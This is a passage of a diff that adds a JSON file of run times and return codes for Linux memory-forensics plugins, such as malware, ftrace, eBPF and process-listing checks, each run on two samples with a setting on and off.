+  "D__linux.malware.keyboard_notifiers.Keyboard_notifiers__on": {
+   "returncode": 0,
+   "seconds": 58.7
+  },
+  "D__linux.malware.keyboard_notifiers.Keyboard_notifiers__off": {
+   "returncode": 0,
+   "seconds": 57.9
+  },
+  "sample1__linux.malware.netfilter.Netfilter__on": {
+   "returncode": 0,
+   "seconds": 100.6
+  },
+  "sample1__linux.malware.netfilter.Netfilter__off": {
+   "returncode": 0,
+   "seconds": 101.1
+  },
+  "D__linux.malware.netfilter.Netfilter__on": {
+   "returncode": 0,
+   "seconds": 114.2
+  },
+  "D__linux.malware.netfilter.Netfilter__off": {
+   "returncode": 0,
+   "seconds": 108.4
+  },
+  "sample1__linux.malware.process_spoofing.ProcessSpoofing__on": {
+   "returncode": 0,
+   "seconds": 32.4
+  },
+  "sample1__linux.malware.process_spoofing.ProcessSpoofing__off": {
+   "returncode": 0,
+   "seconds": 29.8
+  },
+  "D__linux.malware.process_spoofing.ProcessSpoofing__on": {
+   "returncode": 0,
+   "seconds": 26.1
+  },
+  "D__linux.malware.process_spoofing.ProcessSpoofing__off": {
+   "returncode": 0,
+   "seconds": 24.9
+  },
+  "sample1__linux.malware.modxview.Modxview__on": {
+   "returncode": 0,
+   "seconds": 54.1
+  },
+  "sample1__linux.malware.modxview.Modxview__off": {
+   "returncode": 0,
+   "seconds": 54.9
+  },
+  "D__linux.malware.modxview.Modxview__on": {
+   "returncode": 0,
+   "seconds": 61.1
+  },
+  "D__linux.malware.modxview.Modxview__off": {
+   "returncode": 0,
+   "seconds": 59.1
+  },
+  "sample1__linux.tracing.ftrace.CheckFtrace__on": {
+   "returncode": 0,
+   "seconds": 71.2
+  },
+  "sample1__linux.tracing.ftrace.CheckFtrace__off": {
+   "returncode": 0,
+   "seconds": 69.2
+  },
+  "D__linux.tracing.ftrace.CheckFtrace__on": {
+   "returncode": 0,
+   "seconds": 82.4
+  },
+  "D__linux.tracing.ftrace.CheckFtrace__off": {
+   "returncode": 0,
+   "seconds": 77.5
+  },
+  "sample1__linux.elfs.Elfs__on": {
+   "returncode": 0,
+   "seconds": 49.3
+  },
+  "sample1__linux.elfs.Elfs__off": {
+   "returncode": 0,
+   "seconds": 40.8
+  },
+  "D__linux.elfs.Elfs__on": {
+   "returncode": 0,
+   "seconds": 38.0
+  },
+  "D__linux.elfs.Elfs__off": {
+   "returncode": 0,
+   "seconds": 35.7
+  },
+  "sample1__linux.library_list.LibraryList__on": {
+   "returncode": 0,
+   "seconds": 276.0
+  },
+  "sample1__linux.library_list.LibraryList__off": {
+   "returncode": 0,
+   "seconds": 273.4
+  },
+  "D__linux.library_list.LibraryList__on": {
+   "returncode": 0,
+   "seconds": 298.4
+  },
+  "D__linux.library_list.LibraryList__off": {
+   "returncode": 0,
+   "seconds": 283.0
+  },
+  "sample1__linux.capabilities.Capabilities__on": {
+   "returncode": 0,
+   "seconds": 37.5
+  },
+  "sample1__linux.capabilities.Capabilities__off": {
+   "returncode": 0,
+   "seconds": 30.0
+  },
+  "D__linux.capabilities.Capabilities__on": {
+   "returncode": 0,
+   "seconds": 27.7
+  },
+  "D__linux.capabilities.Capabilities__off": {
+   "returncode": 0,
+   "seconds": 23.8
+  },
+  "sample1__linux.kthreads.Kthreads__on": {
+   "returncode": 0,
+   "seconds": 68.8
+  },
+  "sample1__linux.kthreads.Kthreads__off": {
+   "returncode": 0,
+   "seconds": 66.7
+  },
+  "D__linux.kthreads.Kthreads__on": {
+   "returncode": 0,
+   "seconds": 74.8
+  },
+  "D__linux.kthreads.Kthreads__off": {
+   "returncode": 0,
+   "seconds": 70.9
+  },
+  "sample1__linux.ip.Addr__on": {
+   "returncode": 0,
+   "seconds": 31.7
+  },
+  "sample1__linux.ip.Addr__off": {
+   "returncode": 0,
+   "seconds": 28.9
+  },
+  "D__linux.ip.Addr__on": {
+   "returncode": 0,
+   "seconds": 27.3
+  },
+  "D__linux.ip.Addr__off": {
+   "returncode": 0,
+   "seconds": 25.5
+  },
+  "sample1__linux.ip.Link__on": {
+   "returncode": 0,
+   "seconds": 28.8
+  },
+  "sample1__linux.ip.Link__off": {
+   "returncode": 0,
+   "seconds": 26.6
+  },
+  "D__linux.ip.Link__on": {
+   "returncode": 0,
+   "seconds": 24.1
+  },
+  "D__linux.ip.Link__off": {
+   "returncode": 0,
+   "seconds": 24.1
+  },
+  "sample1__linux.boottime.Boottime__on": {
+   "returncode": 0,
+   "seconds": 29.8
+  },
+  "sample1__linux.boottime.Boottime__off": {
+   "returncode": 0,
+   "seconds": 28.7
+  },
+  "D__linux.boottime.Boottime__on": {
+   "returncode": 0,
+   "seconds": 25.7
+  },
+  "D__linux.boottime.Boottime__off": {
+   "returncode": 0,
+   "seconds": 23.5
+  },
+  "sample1__linux.pidhashtable.PIDHashTable__on": {
+   "returncode": 0,
+   "seconds": 28.3
+  },
+  "sample1__linux.pidhashtable.PIDHashTable__off": {
+   "returncode": 0,
+   "seconds": 28.0
+  },
+  "D__linux.pidhashtable.PIDHashTable__on": {
+   "returncode": 0,
+   "seconds": 27.3
+  },
+  "D__linux.pidhashtable.PIDHashTable__off": {
+   "returncode": 0,
+   "seconds": 27.1
+  },
+  "sample1__linux.ptrace.Ptrace__on": {
+   "returncode": 0,
+   "seconds": 31.9
+  },
+  "sample1__linux.ptrace.Ptrace__off": {
+   "returncode": 0,
+   "seconds": 29.1
+  },
+  "D__linux.ptrace.Ptrace__on": {
+   "returncode": 0,
+   "seconds": 27.7
+  },
+  "D__linux.ptrace.Ptrace__off": {
+   "returncode": 0,
+   "seconds": 26.3
+  },
+  "sample1__linux.pscallstack.PsCallStack__on": {
+   "returncode": 0,
+   "seconds": 1424.5
+  },
+  "sample1__linux.pscallstack.PsCallStack__off": {
+   "returncode": 0,
+   "seconds": 1405.8
+  },
+  "D__linux.pscallstack.PsCallStack__on": {
+   "returncode": 0,
+   "seconds": 1948.0
+  },
+  "D__linux.pscallstack.PsCallStack__off": {
+   "returncode": 0,
+   "seconds": 1791.3
+  },
+  "sample1__linux.ebpf.EBPF__on": {
+   "returncode": 0,
+   "seconds": 34.8
+  },
+  "sample1__linux.ebpf.EBPF__off": {
+   "returncode": 0,
+   "seconds": 35.1
+  },
+  "D__linux.ebpf.EBPF__on": {
+   "returncode": 0,
+   "seconds": 40.7
+  },
+  "D__linux.ebpf.EBPF__off": {
+   "returncode": 0,
+   "seconds": 35.3
+  },
+  "sample1__linux.iomem.IOMem__on": {
+   "returncode": 0,
+   "seconds": 41.9
+  },
+  "sample1__linux.iomem.IOMem__off": {
+   "returncode": 0,
+   "seconds": 36.0
+  },
+  "D__linux.iomem.IOMem__on": {
+   "returncode": 0,
+   "seconds": 35.2
+  },
+  "D__linux.iomem.IOMem__off": {
+   "returncode": 0,
+   "seconds": 28.3
+  },
+  "sample1__linux.pagecache.Files__on": {
+   "returncode": 0,
+   "seconds": 129.2
+  },
+  "sample1__linux.pagecache.Files__off": {
+   "returncode": 0,
+   "seconds": 111.6
+  },
+  "D__linux.pagecache.Files__on": {
+   "returncode": 0,
+   "seconds": 65.7
+  },
+  "D__linux.pagecache.Files__off": {
+   "returncode": 0,
+   "seconds": 64.5
+  },
+  "sample1__linux.vmcoreinfo.VMCoreInfo__on": {
+   "returncode": 0,
+   "seconds": 40.8
+  },
+  "sample1__linux.vmcoreinfo.VMCoreInfo__off": {
+   "returncode": 0,
+   "seconds": 48.1
+  },
+  "D__linux.vmcoreinfo.VMCoreInfo__on": {
+   "returncode": 0,
+   "seconds": 41.5
+  },
+  "D__linux.vmcoreinfo.VMCoreInfo__off": {
+   "returncode": 0,
+   "seconds": 32.4
+  }
+ }
+}
